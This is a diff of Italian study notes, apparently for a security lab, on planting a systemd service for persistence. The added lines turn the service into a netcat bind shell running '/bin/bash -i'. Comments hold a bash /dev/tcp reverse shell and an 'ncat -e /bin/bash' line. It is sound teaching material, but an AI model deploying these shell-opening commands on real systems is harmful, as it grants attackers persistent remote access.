@@ -89,13 +89,13 @@ Analogo al precedente, ma bisogna controllare il bit SGID, ```g=s```:
 Per creare un unit file bisogna creare un file ```/etc/systmed/system/<nome-servizio>.service```, definendo i comandi all'avvio nel parametro ```ExecStart```, sotto ```[Service]```:
 ```sh
 [Service]
-ExecStart=/usr/bin/nc -lvp $PORT
+ExecStart=/usr/bin/nc -lvp $PORT -c "/bin/bash -i"
 ```
 Dove ```$PORT``` è la porta usata dalla connessione, questo avvia una connessione TCP in ascolto da qualunque indirizzo. Si inserisce nel file con la sintassi Here Documents:
 ```sh
 cat - > /etc/systemd/system/ex5.service << EOF
 [Service]
-ExecStart=/usr/bin/nc -lvp $PORT
+ExecStart=/usr/bin/nc -lvp $PORT -c "/bin/bash -i"
 EOF
 ```
 In seguito bisogna riavviare systemd, ed avviare il nuovo servizio:
@@ -106,11 +106,11 @@ systemctl enable <nome-servizio>
 
 Per connettersi si può effettuare il comando:
 ```sh
-/bin/bash -i >& /dev/tcp/$HOST/$PORT 0>&1
+nc $HOST $PORT
 ```
 Dove ```$HOST``` è l'indirizzo della macchina, se è la stessa si può usare l'indirizzo di localhost. 
 
-<!-- TODO fix, al contrario -->
+<!-- /bin/bash -i >& /dev/tcp/$HOST/$PORT 0>&1 -->
 <!-- ncat -e /bin/bash 1337 -->
 
 ### 6
